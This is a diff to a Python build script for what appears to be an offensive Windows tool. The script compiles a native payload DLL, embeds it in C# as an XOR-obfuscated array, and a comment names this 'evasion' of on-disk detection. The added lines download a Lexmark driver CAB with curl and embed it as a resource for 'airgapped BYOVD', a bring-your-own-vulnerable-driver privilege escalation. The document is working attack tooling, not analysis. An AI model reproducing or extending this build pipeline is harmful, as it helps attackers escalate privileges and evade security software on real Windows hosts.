@@ -40,6 +40,8 @@ def compile():
     payload_c = os.path.join(HERE, 'payload', 'payload.c')
     payload_dll = os.path.join(HERE, 'payload', 'payload.dll')
     payload_cs = os.path.join(HERE, 'Payload.cs')
+    drivers_dir = os.path.join(HERE, 'drivers')
+    lexmark_cab = os.path.join(drivers_dir, 'LMUD1o40.cab')
     # 1. build the native payload DLL (MinGW)
     subprocess.run(['x86_64-w64-mingw32-gcc', '-shared', '-o', payload_dll, payload_c, '-s'], check=True)
     # 2. embed it as a C# byte array, XOR-obfuscated (evasion: no plaintext DLL on disk)
@@ -54,8 +56,15 @@ def compile():
         f.write("\n    };\n")
         f.write(f"    const byte Key = 0x{key:02X};\n")
         f.write("    public static byte[] Dll\n    {\n        get\n        {\n            var r = new byte[Enc.Length];\n            for (int i = 0; i < Enc.Length; i++) r[i] = (byte)(Enc[i] ^ Key);\n            return r;\n        }\n    }\n}\n")
-    # 3. compile the C# tool
-    subprocess.run(['mcs', '-out:' + EXE, '-r:System.ServiceProcess.dll', SRC, payload_cs], check=True)
+    # 3. fetch the Lexmark driver CAB (embedded as a resource for airgapped BYOVD)
+    if not os.path.exists(lexmark_cab):
+        os.makedirs(drivers_dir, exist_ok=True)
+        url = 'https://github.com/jacob-baines/concealed_position/raw/main/cab_files/ACIDDAMAGE/LMUD1o40.cab'
+        print(f'downloading {url} ...')
+        subprocess.run(['curl', '-sL', '-o', lexmark_cab, url], check=True)
+    # 4. compile the C# tool (embed the CAB as a managed resource)
+    subprocess.run(['mcs', '-out:' + EXE, '-r:System.ServiceProcess.dll',
+                    '-resource:' + lexmark_cab + ',LexmarkCab.cab', SRC, payload_cs, 'Drivers.cs'], check=True)
     print(f'compiled {EXE} ({os.path.getsize(EXE)} bytes, payload {len(data)} bytes, XOR key 0x{key:02X})')
 
 
